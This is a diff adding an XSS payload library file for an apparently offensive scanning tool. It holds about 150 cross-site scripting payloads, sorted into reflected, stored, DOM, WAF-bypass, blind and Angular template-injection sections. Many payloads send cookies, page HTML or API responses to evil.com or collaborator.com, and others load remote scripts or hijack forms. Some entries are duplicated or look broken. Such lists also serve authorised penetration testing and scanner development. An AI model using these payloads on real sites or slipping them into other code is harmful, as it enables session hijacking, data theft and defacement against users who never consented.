@@ -1,0 +1,201 @@
+# ======================================================
+# XSS Payloads - Cross-Site Scripting Attack Library
+# Description: Comprehensive XSS payload collection for reflected, stored, DOM, blind, WAF bypass, and framework-specific attacks
+# Count: 155 payloads
+# Usage: qaher -target URL -payload payloads/xss.txt -type xss
+# Author: Qaher (قاهر) - Al-Wahsh-Lab | Palestine
+# ======================================================
+# Format: payload|type|vector|severity
+
+# ========== Basic/Reflected XSS (50) ==========
+<script>alert(1)</script>|reflected|script|high
+<script>alert('XSS')</script>|reflected|script|high
+<script>alert(document.cookie)</script>|reflected|script|critical
+<script>prompt(1)</script>|reflected|script|high
+<script>confirm(1)</script>|reflected|script|high
+<script>print()</script>|reflected|script|medium
+<script>alert(1)</script>|reflected|script|high
+<script src=http://evil.com/xss.js></script>|reflected|script_src|critical
+<script>fetch('http://evil.com/?c='+document.cookie)</script>|reflected|script|critical
+<img src=x onerror=alert(1)>|reflected|img_onerror|high
+<img src=x onerror=alert(document.cookie)>|reflected|img_onerror|critical
+<img src=1 onerror=eval(atob('YWxlcnQoMSk='))>|reflected|img_onerror|high
+<img src=x onerror=prompt(1)>|reflected|img_onerror|high
+<img src="javascript:alert(1)">|reflected|img_src|high
+<img src=x onmouseover=alert(1)>|reflected|img_mouseover|medium
+<svg onload=alert(1)>|reflected|svg_onload|high
+<svg onload=prompt(1)>|reflected|svg_onload|high
+<svg/onload=alert(1)>|reflected|svg_onload|high
+<body onload=alert(1)>|reflected|body_onload|high
+<body onpageshow=alert(1)>|reflected|body_pageshow|high
+<input onfocus=alert(1) autofocus>|reflected|input_onfocus|high
+<input autofocus onfocus=alert(1)>|reflected|input_autofocus|high
+<textarea onfocus=alert(1) autofocus>|reflected|textarea|high
+<a onmouseover=alert(1)>test</a>|reflected|anchor|medium
+<a href="javascript:alert(1)">click</a>|reflected|anchor_href|high
+<button onfocus=alert(1) autofocus>|reflected|button|high
+<details open ontoggle=alert(1)>|reflected|details|high
+<select autofocus onfocus=alert(1)>|reflected|select|high
+<iframe onload=alert(1)>|reflected|iframe|high
+<iframe src="javascript:alert(1)">|reflected|iframe_src|high
+<object data="javascript:alert(1)">|reflected|object|high
+<form><button formaction="javascript:alert(1)">X</button></form>|reflected|form|high
+<isindex type=image src=x onerror=alert(1)>|reflected|isindex|medium
+<marquee onstart=alert(1)>|reflected|marquee|medium
+<math><mtext><table><mglyph onerror=alert(1)></math>|reflected|math|medium
+<video><source onerror=alert(1)>|reflected|video|high
+<audio src=x onerror=alert(1)>|reflected|audio|high
+<title onpropertychange=alert(1)></title>|reflected|title|medium
+<keygen onfocus=alert(1) autofocus>|reflected|keygen|high
+<meter onfocus=alert(1) autofocus>|reflected|meter|high
+<progress onfocus=alert(1) autofocus>|reflected|progress|high
+<script>eval('alert(1)')</script>|reflected|eval|high
+<script>document.write('<img src=x onerror=alert(1)>')</script>|reflected|doc_write|high
+<script>new Image().src='http://evil.com/?c='+document.cookie</script>|reflected|exfil|critical
+<script>document.location='http://evil.com/?c='+document.cookie</script>|reflected|redirect|critical
+<script>window.open('http://evil.com/?c='+document.cookie)</script>|reflected|window_open|critical
+<script>(new Image()).src='//evil.com/?c='+btoa(document.cookie)</script>|reflected|btoa_exfil|critical
+<svg><desc><img src=x onerror=alert(1)></svg>|reflected|nested_svg|high
+<xss id=x onfocus=alert(1) tabindex=1>#x</xss>|reflected|xss_tag|high
+<math><style>.x{background-image:url()</style>|reflected|math_style|medium
+
+# ========== Stored XSS (20) ==========
+<script>alert('stored')</script>|stored|script|high
+<img src=x onerror=alert('stored')>|stored|img|high
+<svg onload=alert('stored')>|stored|svg|high
+<b onmouseover=alert('stored')>test</b>|stored|bold|medium
+<script>document.cookie='xss='+document.cookie</script>|stored|cookie_theft|critical
+<script>fetch('/api/user?id=1').then(r=>r.text()).then(d=>fetch('//evil.com/?d='+btoa(d)))</script>|stored|api_exfil|critical
+<script>new Image().src='//evil.com/log?q='+encodeURIComponent(document.cookie)</script>|stored|img_exfil|critical
+<script>document.body.innerHTML='<h1>PWNED</h1>'</script>|stored|deface|medium
+<script>setInterval(function(){new Image().src='//evil.com/beacon?id='+document.cookie},5000)</script>|stored|beacon|critical
+<img src=x onerror="fetch('//evil.com/?c='+document.cookie)">|stored|fetch_exfil|critical
+<script>localStorage.setItem('xss','1')</script>|stored|localstorage|medium
+<script>document.forms[0].action='//evil.com/steal'</script>|stored|form_hijack|high
+<script>navigator.sendBeacon('//evil.com/beacon',document.cookie)</script>|stored|sendbeacon|critical
+<script>var i=new Image();i.src='//evil.com/?c='+document.cookie</script>|stored|img_var|critical
+<script>var x=new XMLHttpRequest();x.open('GET','//evil.com/?c='+document.cookie,true);x.send()</script>|stored|xhr_exfil|critical
+<img src=x onerror=alert(document.domain)>|stored|domain_leak|medium
+<script>document.write('<script src=//evil.com/xss.js><\/script>')</script>|stored|script_inject|critical
+<script>$.getScript('//evil.com/xss.js')</script>|stored|jquery|high
+<script>postMessage('xss','*')</script>|stored|postmessage|medium
+<img src=x onerror="eval(atob('YWxlcnQoZG9jdW1lbnQuY29va2llKQ=='))">|stored|b64_eval|high
+
+# ========== DOM XSS (20) ==========
+#innerHTML sinks
+<img src=x onerror=alert(1)>|dom|innerhtml|high
+<svg onload=alert(1)>|dom|innerhtml|high
+<body onload=alert(1)>|dom|innerhtml|high
+
+#document.write sinks
+<script>document.write('<script>alert(1)<\/script>')</script>|dom|doc_write|high
+<script>document.write("<img src=x onerror=alert(1)>")</script>|dom|doc_write_img|high
+<script>document.writeln("<script>alert(1)<\/script>")</script>|dom|doc_writeln|high
+
+#eval sinks
+<script>eval("alert(1)")</script>|dom|eval|high
+<script>eval(atob("YWxlcnQoMSk="))</script>|dom|eval_b64|high
+<script>setTimeout("alert(1)",1)</script>|dom|settimeout|high
+<script>setInterval("alert(1)",100)</script>|dom|setinterval|high
+<script>Function("alert(1)")()</script>|dom|function_ctor|high
+
+#location sinks
+javascript:alert(1)|dom|location_href|high
+javascript:alert(document.cookie)|dom|location_href|critical
+<![CDATA[<script>alert(1)</script>]]>|dom|cdata|high
+
+#onpropertychange/attribute sinks
+<img src=x onerror="with(document)alert(cookie)">|dom|with_stmt|high
+<script>location='javascript:alert(1)'</script>|dom|location_assign|high
+<script>location.href='javascript:alert(1)'</script>|dom|location_href2|high
+<script>location.replace('javascript:alert(1)')</script>|dom|location_replace|high
+<script>window.name=alert(1)</script>|dom|window_name|medium
+#hash/query manipulation
+#"><img src=x onerror=alert(1)>|dom|hash_inject|high
+
+# ========== WAF Bypass XSS (30) ==========
+#Mixed case
+<ScRiPt>alert(1)</ScRiPt>|waf_bypass|mixed_case|high
+<SCRipt>alert(1)</SCRipt>|waf_bypass|upper_case|high
+<sCrIpT>alert(1)</sCrIpT>|waf_bypass|weird_case|high
+
+#Tag breakouts
+"><script>alert(1)</script>|waf_bypass|tag_breakout|high
+'><script>alert(1)</script>|waf_bypass|tag_breakout|high
+</script><script>alert(1)</script>|waf_bypass|close_script|high
+</ScRiPt><sCrIpT>alert(1)</sCrIpT>|waf_bypass|close_mixed|high
+
+#Unicode bypass
+\u003cscript\u003ealert(1)\u003c/script\u003e|waf_bypass|unicode|high
+\\u003cscript\\u003ealert(1)\\u003c/script\\u003e|waf_bypass|esc_unicode|high
+
+#Hex encoding
+<script>eval('\\x61\\x6c\\x65\\x72\\x74\\x28\\x31\\x29')</script>|waf_bypass|hex_eval|high
+<script>String.fromCharCode(97,108,101,114,116,40,49,41)</script>|waf_bypass|charcode|high
+
+#Null byte injection
+%00<script>alert(1)</script>|waf_bypass|null_byte|high
+<%00script>alert(1)</%00script>|waf_bypass|null_tag|high
+
+#Newline/tab injection
+<script>alert(1)</script>|waf_bypass|newline|high
+<script+tab>alert(1)</script>|waf_bypass|tab|high
+
+#Polyglot XSS
+javascript:/*--></title></style></textarea></script></xmp><svg/onload='+/"+/+/onmouseover=1/+/[*/[]/+alert(1)//'>|waf_bypass|polyglot|critical
+jaVasCript:/*-/*`/*\`/*'/*"/**/(/* */oNcliCk=alert() )//%0D%0A%0d%0a//</stYle/</titLe/</teXtarEa/</scRipt/--!>\x3csVg/<sVg/oNloAd=alert()//>\x3e|waf_bypass|polyglot2|critical
+
+#UTF-7 (legacy IE)
++/v8+ADw-script+AD4-alert(1)+ADw-/script+AD4-|waf_bypass|utf7|high
++/v8 +ADw-script+AD4-alert(1)+ADw-/script+AD4|waf_bypass|utf7_b|high
+
+#Nested bypass
+<scr<script>ipt>alert(1)</scr</script>ipt>|waf_bypass|nested|high
+<scr<script>ipt>alert(1)</scr<script>ipt>|waf_bypass|nested2|high
+
+#Without parentheses
+<script>alert(1)<script>|waf_bypass|no_parens|medium
+<script>alert.call(1)</script>|waf_bypass|call|high
+<script>alert.apply(1)</script>|waf_bypass|apply|high
+
+#HTML entities
+&ltscript&gtalert(1)&lt/script&gt|waf_bypass|html_entities|high
+&#x3C;script&#x3E;alert(1)&#x3C;/script&#x3E;|waf_bypass|hex_entities|high
+
+#mXSS (mutation XSS)
+<noscript><p title="</noscript><img src=x onerror=alert(1)>">|waf_bypass|mxss_noscript|high
+<svg><style></style><img src=x onerror=alert(1)>|waf_bypass|mxss_svg|high
+
+# ========== Blind XSS (15) ==========
+"><script src=http://collaborator.com/poll?q={{id}}></script>|blind|collaborator|critical
+"><img src=x onerror=fetch('http://collaborator.com/x?c='+document.cookie)>|blind|cookie_exfil|critical
+<script>fetch('http://collaborator.com/x?u='+encodeURIComponent(document.URL))</script>|blind|url_exfil|critical
+"><svg onload=eval(atob('ZmV0Y2goJ2h0dHA6Ly9jb2xsYWJvcmF0b3IuY29tLz9jPScrZG9jdW1lbnQuY29va2llKQ=='))>|blind|b64_exfil|critical
+<script>document.write('<img src=http://collaborator.com/stolen?c='+btoa(document.cookie)+'>')</script>|blind|doc_write_exfil|critical
+<img src="http://collaborator.com/beacon/{{id}}?c=document.cookie" onerror="this.src='http://collaborator.com/beacon/{{id}}?c=localStorage'">|blind|beacon|critical
+"><script>new Image().src='http://collaborator.com/im?q='+document.cookie</script>|blind|image_exfil|critical
+"><script>var xhr=new XMLHttpRequest();xhr.open('GET','http://collaborator.com/log?c='+document.cookie);xhr.send()</script>|blind|xhr_exfil|critical
+<script>setTimeout(function(){document.location='http://collaborator.com/redir?c='+document.cookie},3000)</script>|blind|timed_redir|critical
+"><script>navigator.sendBeacon('http://collaborator.com/beacon',document.cookie)</script>|blind|sendbeacon|critical
+{{id}}"><script src=http://collaborator.com/script/{{id}}></script>|blind|id_template|critical
+"><img src=x onerror="this.src='http://collaborator.com/err?c='+document.cookie">|blind|error_exfil|critical
+<script>var s=document.createElement('script');s.src='http://collaborator.com/js/{{id}}';document.body.appendChild(s)</script>|blind|dynamic_script|critical
+"><svg/onload="var r=new XMLHttpRequest();r.open('GET','http://collaborator.com/collect?c='+document.cookie);r.send()">|blind|svg_xhr|critical
+<script>(function(){var i=new Image();i.src='http://collaborator.com/pixel/{{id}}?d='+encodeURIComponent(document.documentElement.innerHTML.substring(0,1000));})()</script>|blind|page_exfil|critical
+
+# ========== Angular/SSTI/JS Framework XSS (15) ==========
+{{constructor.constructor('alert(1)')()}}|angular|sandbox_escape|critical
+{{7*7}}|angular|template_test|high
+{{constructor.constructor('fetch("http://evil.com/?c="+document.cookie)')()}}|angular|sandbox_exfil|critical
+{_constructor.constructor('alert(1)')()}|angular|underscore|high
+{{a="constructor";b="constructor";c=a[b];c('alert(1)')()}}|angular|var_escape|critical
+{{a=toString().constructor.prototype;a.charAt=a.trim;$eval('a,b"alert(1)"')}}|angular|prototype|critical
+<div ng-app>{{$on.constructor('alert(1)')()}}</div>|angular|ng_app|high
+{{$new.constructor('alert(1)')()}}|angular|snew|high
+{% raw %}{{$eval.constructor('alert(1)')()}}{% endraw %}|angular|raw|high
+{{a='constructor';b='constructor';c=this[a][b];c('alert(1)')()}}|angular|this|critical
+<ng-template>{{constructor.constructor('alert(1)')()}}</ng-template>|angular|ng_template|high
+{{toString().constructor.prototype.charAt=[];$eval('x=alert(1)')}}|angular|prototype_chain|critical
+{{[].pop.constructor('alert(1)')()}}|angular|array_pop|critical
+{{x=toString().constructor;x.prototype.charAt=x.prototype.charAt;x.prototype.charAt('alert(1)')}}|angular|charat|critical
+${7*7}|vue|vue_template|high
